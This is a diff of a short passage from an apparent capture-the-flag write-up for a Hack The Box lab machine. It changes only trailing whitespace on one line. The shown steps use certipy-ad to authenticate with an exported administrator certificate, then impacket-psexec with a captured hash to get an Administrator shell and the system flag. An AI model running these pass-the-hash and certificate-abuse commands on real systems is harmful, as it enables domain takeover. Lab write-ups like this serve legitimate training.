@@ -89,7 +89,7 @@ Following the Bloodhound recommendations for Linux Abuse, first of all we need t
 7. Now we can authenticate with the exported certificate to get the password hash
    ``certipy-ad auth -pfx administrator.pfx -domain sequel.htb``
 8. Finnally we can use this hash to login as administrator
-   ``impacket-psexec sequel.htb/administrator@10.10.11.51 -hashes 7a8d4e04986afa8ed4060f75e5a0b3ff:7a8d4e04986afa8ed4060f75e5a0b3ff``
+   ``impacket-psexec sequel.htb/administrator@10.10.11.51 -hashes 7a8d4e04986afa8ed4060f75e5a0b3ff:7a8d4e04986afa8ed4060f75e5a0b3ff``  
    Now you have shell access as **Administrator**, only left get the content of the system flag in Administrator home folder.
 
 **SYSTEM FLAG PWNED!**
